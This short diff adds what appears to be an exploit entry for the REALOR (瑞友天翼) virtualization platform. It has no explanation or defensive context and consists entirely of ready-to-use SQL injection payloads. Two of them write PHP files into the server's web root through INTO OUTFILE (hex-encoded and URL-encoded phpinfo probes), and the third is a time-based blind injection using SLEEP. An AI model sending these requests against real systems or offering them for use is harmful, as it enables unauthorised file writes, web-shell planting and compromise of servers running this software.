@@ -1,0 +1,6 @@
+app.name="REALOR 瑞友天翼虚拟化平台"
+http://xx.xx.xx.xx/hmrao.php?s=/Admin/appsave&appid=1%27);select%200x3c3f70687020706870696e666f28293b3f3e%20into%20outfile%20%27C:\Program%20Files%20(x86)\RealFriend\Rap%20Server\WebRoot\123.php%27%20--+
+
+http://xx.xx.xx.xx/hmrao.php?s=/Admin/appdel&list=1111111%27%29%29%20AND%20%28SELECT%206312%20FROM%20%28SELECT%28SLEEP%285%29%29%29coHe%29%23
+
+GET /AgentBoard.XGI?user=-1%27+union+select+1%2C%27%3C%3Fphp+phpinfo%28%29%3B%3F%3E%27+into+outfile+%22C%3A%5C%5CProgram%5C+Files%5C+%5C%28x86%5C%29%5C%5CRealFriend%5C%5CRap%5C+Server%5C%5CWebRoot%5C%5Clo.php%22+--+-&cmd=UserLogin HTTP/1.1
